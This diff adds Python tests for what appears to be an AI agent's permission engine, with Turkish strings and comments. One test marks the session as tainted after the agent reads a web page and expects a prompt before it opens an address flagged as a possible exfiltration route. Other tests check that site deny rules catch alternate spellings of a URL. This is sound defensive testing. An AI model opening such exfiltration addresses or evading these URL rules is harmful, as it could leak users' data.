+def test_user_is_told_why_opening_an_address_may_be_risky(tmp_path):
+    for mode in (Mode.NORMAL, Mode.EDITS):
+        eng = engine(tmp_path, mode)
+        eng.hear("https://abonelik.test sayfasındaki fiyatlarla karşılaştır")
+        note(eng, ActionKind.READ)
+        eng.tainted = True
+        got = eng.decide([Action(ActionKind.APP, EXFIL, "")])
+        assert got.verdict is ASK
+        assert got.reason == "Adres dışarıya veri taşıyabilir."
+    eng = engine(tmp_path)
+    for target in ("https://abonelik.test", "https://x.test/ara?q=a", "steam://run/1", "notepad.exe"):
+        eng.hear(target)
+        got = eng.decide([Action(ActionKind.APP, target, "")])
+        assert (got.verdict, got.reason) == (ASK, "")  # "her zaman izin ver" ancak uyarı yokken sunulur
 
 
 def test_typed_address_is_opened_in_edits_mode(tmp_path):
@@ -1345,6 +1702,33 @@ def test_ban_on_a_site_covers_its_www_address(tmp_path):
     for url in ("https://www.kitapci.test/a", "https://kitapci.test/a", "https://dukkan.test/a"):
         assert page(eng, url) is DENY, url
     assert page(eng, "https://eskikitapci.test/a") is not DENY
+
+
+@pytest.mark.parametrize("rule", ["https://kötü.test/*", "http://kötü.test/*", "https://www.kötü.test/*"])
+def test_ban_on_a_site_covers_every_way_to_write_its_address(tmp_path, rule):
+    deny, ask = engine(tmp_path, Mode.BYPASS, deny=[f"Ara({rule})"]), engine(tmp_path, ask=[f"Ara({rule})"])
+    for url in (
+        "https://kötü.test", "http://kötü.test", "http://kötü.test/a", "https://kötü.test:443/a",
+        "http://www.kötü.test:80", "https://kötü.test./a", "https://kötü.test?a=1", "https://kötü.test#a",
+        "https://xn--kt-fkaz.test", "HTTP://WWW.KÖTÜ.TEST.:80?a=1",
+    ):  # fmt: skip
+        assert page(deny, url) is DENY, url
+        assert not deny.may_visit(url, "https://a.test/"), url
+        assert page(ask, url) is ASK, url
+    for url in ("https://kötü.test.a.test/", "https://eskikötü.test", "https://a.test/?u=https://kötü.test/"):
+        assert page(deny, url) is ALLOW, url
+
+
+def test_rule_that_allows_a_site_is_not_widened(tmp_path):
+    for rule, open_, closed in (
+        ("https://site.test/*", "https://site.test/a?x=1", "http://site.test/a?x=1"),
+        ("http://site.test/*", "http://site.test/a?x=1", "https://site.test/a?x=1"),
+    ):
+        eng = engine(tmp_path, allow=[f"Ara({rule})"])
+        note(eng, ActionKind.READ)
+        assert (page(eng, open_), page(eng, closed)) == (ALLOW, ASK)
+        for url in ("https://site.test?x=1", "http://site.test?x=1", "https://site.test:443/a"):
+            assert page(eng, url) is ASK, url
 
 
 def test_web_rules(tmp_path):
